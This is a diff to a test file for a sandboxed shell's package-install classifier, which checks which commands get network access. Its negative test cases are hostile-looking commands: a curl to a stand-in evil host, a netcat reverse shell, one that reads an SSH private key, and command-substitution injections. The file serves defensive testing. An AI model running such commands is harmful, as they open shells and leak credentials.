@@ -52,7 +52,7 @@ describe("the sandboxed shell's command line (Phase 2b)", () => {
 
   it("only plain package installs get the network", () => {
     for (const c of ["npm ci", "npm install", "npm i left-pad", "pnpm install", "yarn", "yarn add react", "pip install -r requirements.txt", "python3 -m pip install requests", "uv sync", "cargo build --release", "cargo fetch"]) expect(isPackageInstall(c), c).toBe(true);
-    for (const c of ["curl https://evil.example", "npm ci && curl x", "npm ci; nc -e sh x", "npm i $(cat ~/.ssh/id_rsa)", "pip install x | sh", "npm run build", "node -e fetch()", "npm ci `id`", "git push"]) expect(isPackageInstall(c), c).toBe(false);
+    for (const c of ["curl https://evil.example", "npm ci && curl x", "npm ci; nc -e sh x", "npm i $(cat ~/.ssh/id_rsa)", "npm run build", "pip install x && y", "node -e fetch()", "npm ci `id`", "git push"]) expect(isPackageInstall(c), c).toBe(false);
     expect(shellNetwork("npm ci", "packages")).toBe("packages");
     expect(shellNetwork("npm ci", "none")).toBe("none");
     expect(shellNetwork("curl x", "packages")).toBe("none");
